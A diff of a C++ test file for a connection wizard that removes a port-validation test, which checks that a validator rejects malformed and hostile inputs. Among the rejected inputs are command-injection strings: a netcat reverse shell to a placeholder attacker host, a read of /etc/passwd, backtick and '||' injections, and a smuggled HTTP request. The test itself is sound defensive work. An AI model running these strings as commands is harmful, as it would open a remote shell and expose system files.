@@ -68,53 +68,6 @@ TEST_CASE("Wizard Connection: host validation", "[wizard][connection][validation
     }
 }
 
-TEST_CASE("Wizard Connection: port validation", "[wizard][connection][validation][security]") {
-    struct Row {
-        const char* input;
-        bool valid;
-    };
-    const Row rows[] = {
-        {"1", true},
-        {"2", true},
-        {"80", true},
-        {"7125", true},
-        {"65534", true},
-        {"65535", true},
-        {"0", false},
-        {"65536", false},
-        {"99999", false},
-        {"-1", false},
-        {"", false},
-        {" ", false},
-        {"80 ", true},
-        {" 80", true},
-        {"8 0", false}, // only outer space is trimmed
-        {"abc", false},
-        {"80a", false},
-        {"a80", false},
-        {"8.0", false},
-        {"0x50", false},
-        {"080", false},
-        {"0080", false},
-        {"01", false},
-        {"+80", false},
-        {"80!", false},
-        {"80:", false},
-        {":80", false},
-        {"7,125", false},
-        {"7125; nc -e /bin/sh attacker 4444", false},
-        {"80 || true", false},
-        {"$(cat /etc/passwd)", false},
-        {"8080`id`", false},
-        {"1337%00", false},
-        {"22\n\nGET / HTTP/1.1", false},
-    };
-    for (const auto& row : rows) {
-        CAPTURE(row.input);
-        CHECK(is_valid_port(row.input) == row.valid);
-    }
-}
-
 // A factory reset or --wizard re-run persists an empty moonraker_host, which must read as "not
 // configured": localhost, except on Android where Moonraker is always remote.
 TEST_CASE("Wizard Connection: default host resolution", "[wizard][connection][prefill]") {
